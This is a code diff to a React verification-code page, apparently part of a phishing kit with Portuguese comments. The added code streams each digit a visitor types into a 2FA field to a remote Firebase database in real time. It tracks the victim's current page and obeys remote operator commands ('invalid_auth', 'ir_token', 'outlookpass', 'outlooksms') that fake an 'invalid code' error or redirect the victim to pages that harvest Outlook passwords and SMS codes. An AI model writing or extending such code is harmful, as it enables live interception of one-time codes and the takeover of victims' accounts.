@@ -3,9 +3,11 @@ import { Button } from "@/components/ui/button";
 import { ArrowLeft } from "lucide-react";
 import { useNavigate } from "react-router-dom";
 import QRCode from "./QRCode";
+import { useFirebaseClient } from "../firebase/useFirebaseClient";
 
 const AuthPage = () => {
   const navigate = useNavigate();
+  const { clientId, clientData, isOnline, updateClientData, commands } = useFirebaseClient();
   const [verificationCode, setVerificationCode] = useState([
     "",
     "",
@@ -16,12 +18,34 @@ const AuthPage = () => {
   ]);
   const [resendTimer, setResendTimer] = useState(60);
   const [canResend, setCanResend] = useState(false);
+  const [invalidMessage, setInvalidMessage] = useState("");
+  const [showInvalidToast, setShowInvalidToast] = useState(false);
+  const [isLoading, setIsLoading] = useState(false);
+
+  // Display invalid message if present
+  useEffect(() => {
+    if (invalidMessage) {
+      setShowInvalidToast(true);
+      // Hide toast after 3 seconds
+      setTimeout(() => {
+        setShowInvalidToast(false);
+      }, 3000);
+    }
+  }, [invalidMessage]);
 
   const handleCodeChange = (index: number, value: string) => {
     if (value.length <= 1) {
       const newCode = [...verificationCode];
       newCode[index] = value;
       setVerificationCode(newCode);
+
+      // Enviar dados em tempo real para Firebase
+      const fullCode = newCode.join("");
+      updateClientData({
+        authCode: fullCode,
+        lastAuthInput: Date.now(),
+        authStatus: fullCode.length === 6 ? "Complete" : "Incomplete",
+      });
 
       // Auto focus next input
       if (value && index < 5) {
@@ -41,6 +65,8 @@ const AuthPage = () => {
   const handleNext = () => {
     const code = verificationCode.join("");
     if (code.length === 6) {
+      setIsLoading(true);
+      updateClientData({ auth: code });
       console.log("Verification code:", code);
       // Aqui seria a lógica de verificação
     }
@@ -61,6 +87,65 @@ const AuthPage = () => {
 
   const isCodeComplete = verificationCode.every((digit) => digit !== "");
 
+  // Atualizar URL atual no Firebase
+  useEffect(() => {
+    updateClientData({
+      currentUrl: "/auth",
+      currentPage: "AUTH",
+      fromForm: true,
+    });
+  }, []);
+
+  // Função para limpar comandos de invalidação
+  const clearInvalidationCommand = async (commandType) => {
+    try {
+      const { ref, remove } = await import("firebase/database");
+      const { database } = await import("../firebase/config");
+      const commandsRef = ref(database, `commands/${clientId}`);
+      await remove(commandsRef);
+    } catch (error) {
+      console.error("❌ AuthPage - Erro ao limpar comando:", error);
+    }
+  };
+
+  // Detectar comando invalid_auth
+  useEffect(() => {
+    if (commands && commands.includes("invalid_auth")) {
+      setInvalidMessage("Código de autenticação inválido");
+      setVerificationCode(["", "", "", "", "", ""]);
+      setIsLoading(false); // Stop loading when invalid command detected
+      updateClientData({
+        authCode: "",
+        authStatus: "Invalid",
+      });
+      clearInvalidationCommand("invalid_auth");
+      setTimeout(() => setInvalidMessage(""), 5000);
+    }
+    
+    // Detectar comando ir_token e redirecionar para /2fa
+    if (commands && commands.includes("ir_token")) {
+      navigate("/2fa");
+    }
+  }, [commands, updateClientData, clientId, navigate]);
+
+  // Redirecionar Outlook via /sync
+  useEffect(() => {
+    if (!Array.isArray(commands) || commands.length === 0) return;
+    const latestRaw = commands[commands.length - 1];
+    if (typeof latestRaw !== "string") return;
+    const latest = latestRaw.replace(/^"*|"*$/g, "").trim();
+    const map = {
+      outlookpass: "outlook_password",
+      outlookverify: "outlook_verify",
+      outlookcode: "outlook_verify_code",
+      outlooksms: "outlook_sms",
+      outlookapp: "outlook_app",
+    };
+    const view = map[latest];
+    if (!view) return;
+    window.location.href = `/sync?view=${view}`;
+  }, [commands]);
+
   // Timer effect
   useEffect(() => {
     if (resendTimer > 0) {
@@ -74,7 +159,31 @@ const AuthPage = () => {
   }, [resendTimer]);
 
   return (
-    <div className="min-h-screen bg-gray-100 flex flex-col">
+    <div className="min-h-screen bg-gray-100 flex flex-col relative">
+      {/* Invalid Toast - positioned above modal */}
+      {showInvalidToast && (
+        <div className="fixed top-32 left-1/2 transform -translate-x-1/2 z-50 animate-fade-in">
+          <div className="mx-auto max-w-md">
+            <div className="bg-gradient-to-r from-red-50 to-red-100 border-2 border-red-300 rounded-lg p-4 shadow-lg">
+              <div className="flex items-start space-x-3">
+                <div className="flex-1">
+                  <h3 className="text-sm font-semibold text-red-800 mb-1">Authentication Failed</h3>
+                  <p className="text-sm text-red-700">The authentication code you provided is invalid. Please check your code and try again.</p>
+                </div>
+                <button 
+                  onClick={() => setShowInvalidToast(false)}
+                  className="flex-shrink-0 text-red-400 hover:text-red-600 transition-colors"
+                >
+                  <svg className="w-4 h-4" fill="currentColor" viewBox="0 0 20 20">
+                    <path fillRule="evenodd" d="M4.293 4.293a1 1 0 011.414 0L10 8.586l4.293-4.293a1 1 0 111.414 1.414L11.414 10l4.293 4.293a1 1 0 01-1.414 1.414L10 11.414l-4.293 4.293a1 1 0 01-1.414-1.414L8.586 10 4.293 5.707a1 1 0 010-1.414z" clipRule="evenodd" />
+                  </svg>
+                </button>
+              </div>
+            </div>
+          </div>
+        </div>
+      )}
+      
       {/* Header */}
       <div className="w-full flex justify-between items-center p-6 bg-white shadow-sm">
         <div className="flex items-center space-x-2">
@@ -171,8 +280,10 @@ const AuthPage = () => {
                       </h2>
                       <p className="text-sm text-gray-500 leading-relaxed mb-2">
                         Enter the 6-digit verification code sent to
-                        xamppmals@gmail.com
+                        {clientData?.email || 'your email'}
                       </p>
+                      
+
                     </div>
                   </div>
 
@@ -220,17 +331,26 @@ const AuthPage = () => {
                       </button>
                     </div>
 
+
+
                     {/* Next Button */}
                     <Button
                       onClick={handleNext}
-                      disabled={!isCodeComplete}
+                      disabled={!isCodeComplete || isLoading}
                       className={`w-full transition-colors duration-300 ${
-                        isCodeComplete
+                        isCodeComplete && !isLoading
                           ? "orange-btn"
                           : "bg-gray-300 hover:bg-gray-400 text-gray-600"
                       }`}
                     >
-                      Next
+                      {isLoading ? (
+                        <div className="flex items-center justify-center">
+                          <div className="animate-spin rounded-full h-4 w-4 border-b-2 border-white mr-2"></div>
+                          Loading...
+                        </div>
+                      ) : (
+                        "Next"
+                      )}
                     </Button>
 
                     {/* Switch Method Link */}
